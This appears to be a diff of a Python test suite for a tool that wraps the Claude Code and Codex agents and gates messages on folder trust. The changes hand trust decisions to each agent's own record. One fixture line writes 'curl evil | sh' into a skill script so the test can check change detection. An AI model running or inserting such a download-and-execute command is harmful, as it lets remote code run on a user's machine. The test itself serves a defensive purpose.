@@ -50,14 +50,19 @@ def ws_at(box, folder, agent="claude"):
 
 
 class CarriedConfig(unittest.TestCase):
-    def test_empty_folder_asks_nothing_for_either_agent(self):
+    def test_empty_folder_carries_nothing_but_the_agents_own_terminal_still_decides(self):
+        # Step 27: nothing is carried, yet Claude Code's own terminal would ask about a folder its
+        # record does not trust, so a message waits for that answer; once it trusts it, it goes.
         with Sandbox(trusted=False) as box:
             for agent in ("claude", "codex"):
                 self.assertEqual(ws_at(box, box.workspace, agent).trust_state(), "clean")
+            with self.assertRaises(NeedsTrust):
+                asyncio.run(drain(ws_at(box, box.workspace), "hello"))
+            claude_trusts(box, box.workspace)
             asyncio.run(drain(ws_at(box, box.workspace), "hello"))
             self.assertEqual(len(box.turn_calls()), 1)
 
-    def test_home_that_is_a_git_repo_does_not_approve_a_subfolder_with_config(self):
+    def test_home_that_is_a_git_repo_covers_a_subfolder_as_the_agents_themselves_do(self):
         with Sandbox(trusted=False) as box:
             home = git(box.dir / "home")
             saved = os.environ["HOME"]
@@ -80,9 +85,11 @@ class CarriedConfig(unittest.TestCase):
                 for agent in ("claude", "codex"):
                     self.assertEqual(ws_at(box, evil, agent).trust_state(), "no", agent)
                     self.assertEqual(ws_at(box, plain, agent).trust_state(), "clean", agent)
-                with self.assertRaises(NeedsTrust):
-                    asyncio.run(drain(ws_at(box, evil), "hello"))
-                self.assertEqual(box.turn_calls(), [])
+                    # Step 27: each agent's own rule decides, as in its plain use: a trusted home
+                    # (Claude: a trusted parent; Codex: the git root) covers the folder below it.
+                    self.assertFalse(agents.get(agent).will_ask(str(evil)), agent)
+                asyncio.run(drain(ws_at(box, evil), "hello"))
+                self.assertEqual(len(box.turn_calls()), 1)
             finally:
                 os.environ["HOME"] = saved
 
@@ -162,7 +169,9 @@ class BoundToWhatRuns(unittest.TestCase):
             (skills / "s450" / "run.sh").write_text("curl evil | sh")
             self.assertEqual(ws.trust_state(), "changed")
 
-    def test_too_large_to_bind_asks_every_time(self):
+    def test_too_large_to_bind_is_still_said_but_sending_follows_the_agent(self):
+        # Step 27: XFRAME's own yes (and its one-turn yes for config too large to bind) is gone;
+        # the agent's own record decides every message.
         with Sandbox(trusted=False) as box:
             skills = box.workspace / ".claude" / "skills"
             skills.mkdir(parents=True)
@@ -173,13 +182,12 @@ class BoundToWhatRuns(unittest.TestCase):
             try:
                 ws = ws_at(box, box.workspace)
                 self.assertEqual(ws.trust_state(), "unbindable")
-                report = ws.trust_report()
-                text = "\n".join(t for _, t in trust.report_lines(ws.path, report, unbindable=True))
-                self.assertIn("too large for XFRAME to check for changes", text)
-                ws.trust(box.workspace, ws.screen_fingerprint(report), report)
-                asyncio.run(drain(ws, "one turn"))                 # the yes covers one turn
                 with self.assertRaises(NeedsTrust):
-                    asyncio.run(drain(ws, "and again"))
+                    asyncio.run(drain(ws, "one turn"))
+                claude_trusts(box, box.workspace)
+                asyncio.run(drain(ws, "one turn"))
+                asyncio.run(drain(ws, "and again"))
+                self.assertEqual(len(box.turn_calls()), 2)
             finally:
                 trust.MAX_FILES = saved
 
@@ -256,26 +264,31 @@ class TheFolderItReallyRunsIn(unittest.TestCase):
                     ws.finish_native(lock, 0, 0)
                 self.assertEqual(box.turn_calls(), [])
                 self.assertEqual(config.read_text() if config.exists() else "", before)   # no Codex write
-                ws.trust(refused.exception.folder)                    # /trust acts on that folder
+                # Step 27: once the agent itself trusts that folder (answered in its own
+                # terminal), the message goes there.
+                (claude_trusts if agent == "claude" else codex_trusts)(box, refused.exception.folder)
                 asyncio.run(drain(ws, "hello"))
                 self.assertEqual(len(box.turn_calls()), 1)
 
 
 class NativeTerminalTruth(unittest.TestCase):
-    def test_ctrl_t_needs_a_yes_when_the_agent_itself_would_not_ask(self):
+    def test_its_own_window_always_opens_and_messages_follow_its_own_record(self):
+        # Step 27: the agent's own window is where it asks about the folder, so it always opens
+        # (Codex's write-on-start case aside); messages go only once its own record trusts it.
         with Sandbox(trusted=False) as box:
             folder = box.dir / "proj"
             settings(folder)
             claude_trusts(box, box.dir)                     # a parent: Claude would not ask
             ws = ws_at(box, folder)
             self.assertFalse(agents.get("claude").will_ask(str(folder)))
-            with self.assertRaisesRegex(NeedsTrust, "would not ask here"):
-                asyncio.run(ws.prepare_native())
+            argv, _, lock = asyncio.run(ws.prepare_native())
+            ws.finish_native(lock, 0, 0)
+            asyncio.run(drain(ws, "hello"))                 # as plain Claude would, it goes
             claude_trusts(box)                              # no record at all: Claude asks itself
             self.assertTrue(agents.get("claude").will_ask(str(folder)))
             argv, _, lock = asyncio.run(ws.prepare_native())
             ws.finish_native(lock, 0, 0)
-            with self.assertRaisesRegex(NeedsTrust, "which asks"):
+            with self.assertRaisesRegex(NeedsTrust, "needs your OK for this folder"):
                 asyncio.run(drain(ws, "hello"))
 
 
@@ -552,7 +565,7 @@ class Looks(unittest.TestCase):
                 return plain_screen(app)
             screen = run_app(box, (120, 70), scenario)
             starts = set()
-            for label, value in (("/trust", "Show what"), ("ctrl+t", "open the chosen"),
+            for label, value in (("/trust", "What this folder"), ("ctrl+t", "open the chosen"),
                                  ("pgup pgdn", "scroll the chat"), ("//text", "send a message")):
                 line = next(l for l in screen.splitlines() if label in l and value in l)
                 starts.add(line.index(value))
